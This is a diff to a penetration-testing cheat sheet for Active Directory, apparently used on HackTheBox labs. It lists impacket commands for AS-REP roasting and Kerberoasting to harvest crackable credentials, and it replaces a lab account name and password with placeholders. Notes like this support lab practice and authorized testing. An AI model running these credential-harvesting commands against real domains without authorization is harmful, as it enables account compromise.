@@ -18,8 +18,8 @@ Find out usernames and credentials. Also check for known vulnerabilities to be e
 
 `impacket-GetNPUsers -dc-ip 10.10.10.179 -no-pass domain.com/username`
 
-`impacket-GetUserSPNs active.htb/svc_tgs:GPPstillStandingStrong2k18 -dc-ip 10.10.10.100 -request`
-if clock skew too great → ntpdate 10.10.10.100
+`impacket-GetUserSPNs domain.com/username:password -dc-ip 10.10.10.179 -request`
+if clock skew too great → ntpdate 10.10.10.179
 
 
 ## Bruteforce users
